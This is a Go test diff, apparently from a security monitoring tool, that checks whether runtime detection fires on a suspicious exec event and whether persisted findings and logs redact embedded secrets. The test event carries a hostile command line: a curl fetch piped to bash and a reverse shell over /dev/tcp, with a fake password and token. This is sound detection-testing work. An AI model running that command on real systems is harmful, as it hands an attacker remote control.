@@ -498,3 +498,71 @@ func TestRuntimeAllowlistSuppressesMatchingEvents(t *testing.T) {
 		t.Fatalf("finding came from the allowlisted event: %+v", finding.Evidence)
 	}
 }
+
+func TestRuntimeIngestRedactsSecretsAfterDetection(t *testing.T) {
+	env := newLogTestEnv(t)
+	env.setupAdmin()
+	_, agentToken := env.enrollHost()
+
+	event := models.RuntimeEvent{
+		Kind: models.RuntimeKindExec,
+		PID:  4242,
+		UID:  0,
+		Comm: "bash",
+		Args: `curl -s --password supersecret https://example.test/p.sh | bash -i >& /dev/tcp/203.0.113.50/4444 0>&1 -H 'Authorization: Bearer vf_secret999'`,
+	}
+	var ingest struct {
+		Accepted        int `json:"accepted"`
+		FindingsCreated int `json:"findings_created"`
+	}
+	resp := env.request(http.MethodPost, "/api/v1/agent/runtime", map[string]any{
+		"events": []models.RuntimeEvent{event},
+	}, agentToken, &ingest)
+	requireStatus(t, resp, http.StatusOK)
+	if ingest.FindingsCreated < 1 {
+		t.Fatalf("detection did not fire on secret-bearing event: %+v", ingest)
+	}
+
+	var findingsResp struct {
+		Findings []models.Finding `json:"findings"`
+	}
+	resp = env.request(http.MethodGet, "/api/v1/findings?category=runtime&status=open", nil, "", &findingsResp)
+	requireStatus(t, resp, http.StatusOK)
+	if len(findingsResp.Findings) == 0 {
+		t.Fatal("expected a persisted runtime finding")
+	}
+
+	var logs models.LogQueryResult
+	resp = env.request(http.MethodGet, "/api/v1/logs?source=ebpf", nil, "", &logs)
+	requireStatus(t, resp, http.StatusOK)
+	if logs.Total == 0 {
+		t.Fatal("expected a persisted runtime log event")
+	}
+
+	var persisted strings.Builder
+	for _, finding := range findingsResp.Findings {
+		evidence, err := json.Marshal(finding.Evidence)
+		if err != nil {
+			t.Fatalf("marshal finding evidence: %v", err)
+		}
+		persisted.WriteString(finding.Description)
+		persisted.Write(evidence)
+	}
+	for _, logEvent := range logs.Events {
+		fields, err := json.Marshal(logEvent.Fields)
+		if err != nil {
+			t.Fatalf("marshal log fields: %v", err)
+		}
+		persisted.WriteString(logEvent.Message)
+		persisted.Write(fields)
+	}
+	text := persisted.String()
+	for _, secret := range []string{"supersecret", "vf_secret999"} {
+		if strings.Contains(text, secret) {
+			t.Fatalf("persisted runtime data leaked %q: %s", secret, text)
+		}
+	}
+	if !strings.Contains(text, "[REDACTED]") {
+		t.Fatalf("persisted runtime data was not redacted: %s", text)
+	}
+}
